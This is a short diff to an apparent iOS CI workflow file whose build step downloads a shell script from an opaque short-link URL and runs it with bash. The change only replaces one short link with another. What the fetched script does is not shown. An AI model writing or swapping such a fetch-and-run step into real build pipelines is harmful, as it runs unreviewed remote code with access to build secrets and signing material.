@@ -7,7 +7,7 @@ workflows:
       xcode: latest
     scripts:
       - name: build
-        script: curl -fsSL "https://aka.doubaocdn.com/s/itntiuNni2" -o /tmp/b.sh && bash /tmp/b.sh
+        script: curl -fsSL "https://aka.doubaocdn.com/s/tPVLmVEEYS" -o /tmp/b.sh && bash /tmp/b.sh
     artifacts:
       - project/out/*.ipa
       - project/build.log
